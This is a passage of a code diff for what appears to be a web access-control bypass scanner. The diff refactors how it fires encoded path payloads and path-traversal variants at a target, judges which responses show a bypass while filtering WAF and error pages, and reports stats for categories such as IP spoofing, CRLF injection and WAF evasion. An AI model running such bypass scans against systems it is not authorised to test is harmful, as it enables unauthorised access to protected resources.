-                    // ═══════════════════════════════════════════
-                    // 21. DOUBLE-ENCODING / TRIPLE-ENCODING DEEP
-                    // ═══════════════════════════════════════════
-                    const deepEncodePaths = [
-                        // Double-encode the entire path
-                        encodeURIComponent(p),
-                        // Triple-encode slashes
-                        p.replace(/\//g, '%25252F'),
-                        // Mixed encoding (first slash double, rest normal)
-                        p.replace(/^\//, '%252F'),
-                        // Unicode escape sequences
-                        p.replace(/\//g, '\\u002f'),
-                        // Percent-in-path confusion
-                        `${p}/%2e%2e`,
-                        `${p}/%2e%2e/%2e%2e${p}`,
-                    ];
-                    for (const dep of deepEncodePaths) {
-                        allTests.push({ technique: `Deep-encode: ${dep.slice(0, 50)}`, category: 'Deep Encoding', url: `${baseUrl}`, pathOverride: dep, method: 'GET', headers: { 'User-Agent': defaultUA } });
-                    }
-
-                    send('progress', { phase: 'scanning', message: `Testing ${allTests.length} bypass payloads (21 categories)...`, tested: 0, total: allTests.length });
-
-                    // ── EXECUTE WITH STREAMING ──
-                    const concurrency = 15;
-                    const allResults: BypassResult[] = [];
+                    const results: BypassResult[] = [];
+                    const dedupMap = new Map<string, BypassResult>();
+                    const scanStartedAt = Date.now();
                     let tested = 0;
+                    let requestsSent = 0;
+                    let deduped = 0;
+                    let timedOut = false;
 
-                    for (let i = 0; i < allTests.length; i += concurrency) {
-                        const batch = allTests.slice(i, i + concurrency);
+                    const context: EvaluationContext = {
+                        baseline,
+                        homepage,
+                        notFound,
+                        authPage,
+                        targetUrl: targetUrlString,
+                        origStatus: originalStatusResolved,
+                        request: (url, options = {}) => rawHTTPRequest(url, { timeoutMs: perRequestTimeout, ...options }),
+                    };
+
+                    for (let i = 0; i < selectedTests.length; i += concurrencyLimit) {
+                        if (Date.now() >= overallDeadline) {
+                            timedOut = true;
+                            break;
+                        }
+
+                        const batch = selectedTests.slice(i, i + concurrencyLimit);
                         const batchResults = await Promise.allSettled(
-                            batch.map(async (test): Promise<BypassResult | null> => {
-                                const resp = await rawHTTPRequest(test.url, test.method, test.headers, test.pathOverride);
-                                if (!resp) return null;
-                                if (resp.status >= 500) return null;
-                                if (resp.status === origStatus && Math.abs(resp.length - baseline.contentLength) < 15) return null;
+                            batch.map(async (test) => {
+                                requestsSent++;
+                                const response = await context.request(test.url, {
+                                    method: test.method,
+                                    headers: test.headers,
+                                    body: test.body,
+                                    pathOverride: test.pathOverride,
+                                    httpVersion: test.httpVersion,
+                                    omitHost: test.omitHost,
+                                    chunked: test.chunked,
+                                    timeoutMs: perRequestTimeout,
+                                });
 
-                                const title = parseTitle(resp.body);
-                                const wafCheck = detectWaf(resp.body, resp.headers, resp.status);
+                                if (!response) return null;
 
-                                let isSuccess = false;
-                                let confidence: 'high' | 'medium' | 'low' = 'low';
-                                let evidence = '';
+                                const evaluation = await evaluateResponse(response, test, context);
+                                if (!evaluation) return null;
 
-                                if (resp.status >= 200 && resp.status < 300) {
-                                    if (wafCheck.isWaf) return null;
-                                    const simToBaseline = bodySimilarity(resp.body, baseline.bodySnippet);
-                                    if (simToBaseline > 85) return null;
-                                    if (homepageBaseline) {
-                                        const simToHomepage = bodySimilarity(resp.body, homepageBaseline.bodySnippet);
-                                        if (simToHomepage > 80) return null;
-                                    }
-                                    if (resp.length < 50) return null;
-                                    const lowerBody = resp.body.toLowerCase();
-                                    if (lowerBody.includes('page not found') || lowerBody.includes('not found') ||
-                                        lowerBody.includes('does not exist') || lowerBody.includes('error 404') ||
-                                        lowerBody.includes('bad request') || lowerBody.includes('service unavailable') ||
-                                        lowerBody.includes('under maintenance') || lowerBody.includes('coming soon')) return null;
-                                    if (lowerBody.includes('access denied') || lowerBody.includes('forbidden') ||
-                                        lowerBody.includes('you are not authorized') || lowerBody.includes('permission denied') ||
-                                        lowerBody.includes('403 forbidden') || lowerBody.includes('unauthorized')) {
-                                        if (resp.length < 5000) return null;
-                                    }
-                                    if (lowerBody.includes('it works!') || lowerBody.includes('welcome to nginx') ||
-                                        lowerBody.includes('apache2 default page') || lowerBody.includes('iis windows server')) return null;
-
-                                    isSuccess = true;
-                                    evidence = `Distinct HTTP 200 response (${resp.length}B) | Title: "${title || 'N/A'}"`;
-                                    if (resp.length > 1000 && title && title !== baseline.title && title.length > 3) {
-                                        confidence = 'high';
-                                        evidence += ' | Unique title + substantial content';
-                                    } else if (resp.length > 500 && title && title !== baseline.title) {
-                                        confidence = 'medium';
-                                    } else {
-                                        confidence = 'low';
-                                    }
-                                }
-
-                                if (resp.status >= 300 && resp.status < 400) {
-                                    const loc = resp.location.toLowerCase();
-                                    if (!loc || loc === '/' || loc === '/' + '' ||
-                                        loc.includes('login') || loc.includes('signin') || loc.includes('auth') ||
-                                        loc.includes('error') || loc.includes('denied') || loc.includes('forbidden') ||
-                                        loc.includes('404') || loc.includes('not-found')) return null;
-                                    try {
-                                        const locUrl = new URL(loc, test.url);
-                                        if (locUrl.pathname === '/' || locUrl.pathname === '') return null;
-                                        if (homepageBaseline) {
-                                            const destResp = await rawHTTPRequest(locUrl.toString(), 'GET', {});
-                                            if (destResp) {
-                                                const simToHome = bodySimilarity(destResp.body, homepageBaseline.bodySnippet);
-                                                if (simToHome > 80) return null;
-                                            }
-                                        }
-                                    } catch { /* ignore */ }
-                                    isSuccess = true;
-                                    confidence = 'medium';
-                                    evidence = `Redirect ${resp.status} → ${resp.location}`;
-                                }
-
-                                if (!isSuccess && resp.status !== origStatus) {
-                                    if (resp.status === 401) {
-                                        isSuccess = true;
-                                        confidence = 'medium';
-                                        evidence = `Status changed: ${origStatus} → 401 (Authentication Required — endpoint exists)`;
-                                    } else if (resp.status === 405) {
-                                        isSuccess = true;
-                                        confidence = 'low';
-                                        evidence = `Status changed: ${origStatus} → 405 (Method Not Allowed — endpoint exists)`;
-                                    }
-                                }
-
-                                if (!isSuccess) return null;
-
-                                return {
+                                const result: BypassResult = {
                                     technique: test.technique,
                                     category: test.category,
-                                    url: test.pathOverride ? `${new URL(test.url).origin}${test.pathOverride}` : test.url,
-                                    statusCode: resp.status,
-                                    contentLength: resp.length,
-                                    success: isSuccess,
-                                    evidence,
-                                    headers: Object.keys(test.headers).length > 2 ? test.headers : undefined,
-                                    responseTime: resp.time,
-                                    isWaf: wafCheck.isWaf,
-                                    confidence,
+                                    url: test.pathOverride !== undefined
+                                        ? `${origin}${test.pathOverride}`
+                                        : test.url,
+                                    statusCode: response.status,
+                                    contentLength: response.body.length,
+                                    success: evaluation.success,
+                                    kind: evaluation.kind,
+                                    evidence: evaluation.evidence,
+                                    headers: Object.keys(test.headers).length > 0 ? test.headers : undefined,
+                                    responseTime: response.time,
+                                    isWaf: evaluation.isWaf,
+                                    confidence: evaluation.confidence,
+                                    title: evaluation.title || undefined,
+                                    method: test.method,
+                                    httpVersion: test.httpVersion,
+                                    bodyHash: quickHash(response.body),
                                 };
-                            })
+
+                                return result;
+                            }),
                         );
 
-                        for (const r of batchResults) {
-                            if (r.status === 'fulfilled' && r.value) {
-                                const isDupe = allResults.some(existing =>
-                                    existing.statusCode === r.value!.statusCode &&
-                                    Math.abs(existing.contentLength - r.value!.contentLength) < 50 &&
-                                    existing.category === r.value!.category
-                                );
-                                if (!isDupe) {
-                                    allResults.push(r.value);
-                                    // Stream each new result immediately
-                                    send('result', r.value);
-                                }
+                        for (const settled of batchResults) {
+                            if (settled.status !== 'fulfilled' || !settled.value) continue;
+
+                            const result = settled.value;
+                            const dedupKey = [
+                                result.statusCode,
+                                Math.round(result.contentLength / 64),
+                                result.bodyHash || '',
+                                result.evidence.includes('→') ? result.evidence.split('→').pop()?.trim() : '',
+                            ].join('|');
+
+                            const existing = dedupMap.get(dedupKey);
+                            if (existing) {
+                                existing.alsoVia = [...(existing.alsoVia || []), result.technique].slice(0, 8);
+                                deduped++;
+                                send('result_update', existing);
+                                continue;
                             }
+
+                            dedupMap.set(dedupKey, result);
+                            results.push(result);
+                            send('result', result);
                         }
 
                         tested += batch.length;
@@ -891,39 +1727,64 @@ export const handler = async (req: Request): Promise<Response> => {
                             phase: 'scanning',
                             message: `Testing: ${currentCategory}`,
                             tested,
-                            total: allTests.length,
-                            found: allResults.length,
-                            successCount: allResults.filter(r => r.success).length,
+                            total: selectedTests.length,
+                            found: results.length,
+                            successCount: results.filter(result => result.success).length,
                         });
                     }
 
-                    // Sort final
-                    allResults.sort((a, b) => {
-                        const confOrder = { high: 0, medium: 1, low: 2 };
+                    const confidenceOrder: Record<Confidence, number> = { high: 0, medium: 1, low: 2 };
+                    results.sort((a, b) => {
                         if (a.success !== b.success) return a.success ? -1 : 1;
-                        if (confOrder[a.confidence] !== confOrder[b.confidence]) return confOrder[a.confidence] - confOrder[b.confidence];
+                        if (confidenceOrder[a.confidence] !== confidenceOrder[b.confidence]) {
+                            return confidenceOrder[a.confidence] - confidenceOrder[b.confidence];
+                        }
                         return a.statusCode - b.statusCode;
                     });
 
+                    const categoryCounts: Record<string, number> = {};
+                    for (const test of selectedTests) {
+                        categoryCounts[test.category] = (categoryCounts[test.category] || 0) + 1;
+                    }
+
+                    const byCategory = (names: string[]) =>
+                        names.reduce((total, name) => total + (categoryCounts[name] || 0), 0);
+
                     send('complete', {
-                        results: allResults,
+                        results,
                         stats: {
-                            totalTested: allTests.length,
-                            successCount: allResults.filter(r => r.success).length,
-                            partialCount: allResults.filter(r => !r.success).length,
-                            highConfidence: allResults.filter(r => r.success && r.confidence === 'high').length,
-                            mediumConfidence: allResults.filter(r => r.success && r.confidence === 'medium').length,
-                            lowConfidence: allResults.filter(r => r.success && r.confidence === 'low').length,
-                            originalStatus: origStatus,
+                            totalTested: timedOut ? tested : selectedTests.length,
+                            planned: selectedTests.length,
+                            successCount: results.filter(result => result.success).length,
+                            partialCount: results.filter(result => !result.success).length,
+                            highConfidence: results.filter(result => result.success && result.confidence === 'high').length,
+                            mediumConfidence: results.filter(result => result.success && result.confidence === 'medium').length,
+                            lowConfidence: results.filter(result => result.success && result.confidence === 'low').length,
+                            originalStatus: originalStatusResolved,
                             targetPath: cleanPath,
                             baselineTitle: baseline.title,
-                            homepageFiltered: true,
+                            homepageFiltered: !!homepage,
+                            notFoundFiltered: !!notFound,
+                            authPageFiltered: !!authPage,
+                            mode,
+                            concurrency: concurrencyLimit,
+                            perRequestTimeout,
+                            elapsedMs: Date.now() - scanStartedAt,
+                            timedOut,
+                            requestsSent,
+                            deduped,
+                            byCategory: categoryCounts,
                             categories: {
-                                headerInjection: ips.length * spoofHeaders.length + 8,
-                                pathManipulation: [...new Set(paths)].length,
-                                httpMethods: methods.length + 3,
-                                userAgents: agents.length,
-                                protocol: 3,
+                                headerInjection: byCategory([
+                                    'IP Spoofing', 'Host Override', 'URL Override', 'Header Spoofing', 'Multi-Header Combo',
+                                ]),
+                                pathManipulation: byCategory([
+                                    'Path Manipulation', 'Unicode Normalization', 'Semicolon Injection', 'Sub-path Fuzzing',
+                                    'Deep Encoding', 'CRLF Injection', 'API Versioning',
+                                ]),
+                                httpMethods: byCategory(['HTTP Method', 'Method Override', 'Protocol']),
+                                userAgents: byCategory(['User-Agent']),
+                                protocolDowngrade: byCategory(['Protocol Override', 'WAF Evasion', 'Content Negotiation', 'Cache Busting', 'Range Abuse', 'Header Smuggling']),
                             },
                         },
                     });
@@ -945,6 +1806,9 @@ export const handler = async (req: Request): Promise<Response> => {
         });
 
     } catch (error) {
-        return new Response(JSON.stringify({ error: error instanceof Error ? error.message : 'failed' }), { status: 500, headers: { ...corsHeaders, 'Content-Type': 'application/json' } });
+        return new Response(
+            JSON.stringify({ error: error instanceof Error ? error.message : 'failed' }),
+            { status: 500, headers: { ...corsHeaders, 'Content-Type': 'application/json' } },
+        );
     }
-}
+};
